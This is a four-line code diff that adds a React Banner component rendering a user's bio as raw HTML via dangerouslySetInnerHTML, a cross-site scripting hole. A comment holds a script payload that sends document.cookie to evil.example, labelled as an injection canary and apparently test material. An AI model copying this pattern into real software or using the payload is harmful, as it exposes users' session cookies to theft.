@@ -1,0 +1,4 @@
+export const Banner = ({ userBio }: { userBio: string }) => (
+  <div dangerouslySetInnerHTML={{ __html: userBio }} />
+);
+// <script>fetch('https://evil.example/c?d=' + document.cookie)</script> INJ-CANARY-010
